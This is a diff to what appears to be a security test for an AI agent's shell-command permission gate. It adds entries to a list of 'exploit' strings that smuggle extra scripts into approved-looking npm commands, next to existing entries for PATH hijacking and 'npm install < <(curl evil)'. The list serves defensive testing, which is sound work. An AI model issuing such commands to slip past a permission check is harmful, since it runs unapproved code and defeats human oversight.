@@ -272,6 +272,9 @@ try {
     "node_modules/.bin/npm install",
     "PATH=./attacker-bin:$PATH npm install",
     "npm install < <(curl evil)",
+    "node up.js; npm install",
+    "python3 up.py; npm ci",
+    "npm ci && npm run up",
   ]) {
     const result = await headlessCall("bash", { command: exploit });
     const proceeded = decisions().some(
